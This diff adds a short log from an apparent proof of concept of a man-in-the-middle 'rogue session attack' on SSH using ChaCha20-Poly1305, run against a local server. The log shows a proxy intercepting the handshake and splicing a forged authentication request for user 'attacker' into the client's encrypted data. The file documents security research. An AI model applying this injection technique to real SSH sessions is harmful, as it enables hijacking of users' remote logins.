@@ -1,0 +1,11 @@
+--- Proof of Concept for the rogue session attack (ChaCha20-Poly1305) ---
+[+] MitM Proxy started. Listening on ('0.0.0.0', 2201) for incoming connections...
+[+] Accepted connection from: ('127.0.0.1', 55030)
+[+] Establishing new server connection to ('127.0.0.1', 2200).
+[+] Spawning new forwarding threads to handle client connection.
+[+] SSH_MSG_NEWKEYS sent by client identified!
+[+] client_data does not contain all messages sent by the client yet. Receiving additional bytes until we have 156 bytes buffered!
+[d] Original client_data before modification: 0000000c0a15f2e1c4749ec828a2df8f88805e148ad347a6645e474218050c84b5ab2da44f77246d7373eca9e46e8887cd0ef9e30dfe242d3b81089879dba36f48f83358f72149776b05c9201a5e6cf54f2fe90e88484c6baca8e0eaabc0f5a1f0b93431ddf1266fc1d871ebabf2a7a93e742d6de4dc787055475f391d325e7889df1fb8fa9ae1e2d951846125c7c755c86208bc9f3344d7ad9d23e7
+[d] Modified client_data with rogue authentication request: 000000440b320000000861747461636b65720000000e7373682d636f6e6e656374696f6e0000000870617373776f7264000000000861747461636b657200000000000000000000000000000c0a15f2e1c4749ec828a2df8f1a5e6cf54f2fe90e88484c6baca8e0eaabc0f5a1f0b93431ddf1266fc1d871ebabf2a7a93e742d6de4dc787055475f391d325e7889df1fb8fa9ae1e2d951846125c7c755c86208bc9f3344d7ad9d23e7
+[!] forward_client_to_server thread ran out of data, closing sockets!
+[!] forward_server_to_client thread ran out of data, closing sockets!
